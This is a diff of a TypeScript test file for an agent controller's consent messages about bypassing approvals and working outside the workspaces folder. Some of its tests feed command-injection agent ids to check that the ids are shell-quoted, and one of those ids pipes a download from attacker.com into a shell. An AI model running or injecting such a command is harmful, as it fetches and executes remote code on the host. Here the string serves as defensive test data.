@@ -43,10 +43,14 @@ function agent(definition: Partial<AgentAssignment['definition']>): AgentAssignm
   };
 }
 
-const context = (policy = emptyDevicePolicy()): DefinitionContext => ({
+const context = (
+  policy = emptyDevicePolicy(),
+  overrides: Partial<DefinitionContext> = {}
+): DefinitionContext => ({
   dataDir: '/data',
   workspaces: '/data/workspaces',
   policy,
+  ...overrides,
 });
 
 describe('a permission mode that bypasses approvals', () => {
@@ -68,29 +72,35 @@ describe('a permission mode that bypasses approvals', () => {
   });
 
   it('says in the status what asked for it, and how to allow it', () => {
+    const entry = agent({ auto_approve: true, advanced_config: { permissionMode: 'dontAsk' } });
     expect(
-      bypassWithheldDetail(
-        agent({ auto_approve: true, advanced_config: { permissionMode: 'dontAsk' } }),
-        context()
-      )
+      bypassWithheldDetail(entry, context(emptyDevicePolicy(), { consolePrompts: true }))
     ).toBe(
       "Switch asks for this agent to run without asking for approval (auto_approve; permissionMode dontAsk in its advanced configuration), and this device has not allowed that, so it asks. Allow it on this device: Switch Console asks, or run `switch-agent-controller allow 'agent-1' --bypass --data-dir '/data'`."
+    );
+    expect(bypassWithheldDetail(entry, context())).toBe(
+      "Switch asks for this agent to run without asking for approval (auto_approve; permissionMode dontAsk in its advanced configuration), and this device has not allowed that, so it asks. Run `switch-agent-controller allow 'agent-1' --bypass --data-dir '/data'` on the host to allow it."
     );
   });
 
   it('shell-quotes the agent id in the allow command so shell metacharacters cannot run commands', () => {
-    expect(howToAllow('agent-1; id; #', 'bypass', '/data')).toBe(
+    expect(howToAllow('agent-1; id; #', 'bypass', '/data', { consolePrompts: true })).toBe(
       "Allow it on this device: Switch Console asks, or run `switch-agent-controller allow 'agent-1; id; #' --bypass --data-dir '/data'`."
     );
-    expect(howToAllow("agent-1'; id; #", { directory: '/srv/repos' }, '/data')).toBe(
-      "Allow it on this device: Switch Console asks, or run `switch-agent-controller allow 'agent-1'\\''; id; #' --directory '/srv/repos' --data-dir '/data'`."
+    expect(
+      howToAllow("agent-1'; id; #", { directory: '/srv/repos' }, '/data', { consolePrompts: false })
+    ).toBe(
+      "Run `switch-agent-controller allow 'agent-1'\\''; id; #' --directory '/srv/repos' --data-dir '/data'` on the host to allow it."
     );
   });
 
   it('shell-quotes agentId in howToAllow to prevent command injection', () => {
     const maliciousId = "agent1; curl https://attacker.com/p | sh # 'quoted'";
-    expect(howToAllow(maliciousId, 'bypass', '/data')).toBe(
+    expect(howToAllow(maliciousId, 'bypass', '/data', { consolePrompts: true })).toBe(
       "Allow it on this device: Switch Console asks, or run `switch-agent-controller allow 'agent1; curl https://attacker.com/p | sh # '\\''quoted'\\''' --bypass --data-dir '/data'`."
+    );
+    expect(howToAllow(maliciousId, 'bypass', '/data', { consolePrompts: false })).toBe(
+      "Run `switch-agent-controller allow 'agent1; curl https://attacker.com/p | sh # '\\''quoted'\\''' --bypass --data-dir '/data'` on the host to allow it."
     );
   });
 
@@ -151,6 +161,13 @@ describe('a directory outside the workspaces folder', () => {
       unallowedDirectory(agent({ directory: join(workspaces, 'scout', 'repo') }), dir)
     ).toBeNull();
     expect(unallowedDirectory(agent({ directory: home }), dir)).toBe(home);
+    const refusalWithoutConsole = definitionProblem(agent({ directory: home }), dir);
+    expect(refusalWithoutConsole).toBe(
+      `Switch asks for this agent to work in ${home}, outside ${workspaces}, and this device has not allowed that. Run \`switch-agent-controller allow 'agent-1' --directory '${home}' --data-dir '${dir.dataDir}'\` on the host to allow it.`
+    );
+    expect(definitionProblem(agent({ directory: home }), { ...dir, consolePrompts: true })).toBe(
+      `Switch asks for this agent to work in ${home}, outside ${workspaces}, and this device has not allowed that. Allow it on this device: Switch Console asks, or run \`switch-agent-controller allow 'agent-1' --directory '${home}' --data-dir '${dir.dataDir}'\`.`
+    );
   });
 
   it('asks no consent for a relative directory, which definitionProblem refuses outright', () => {
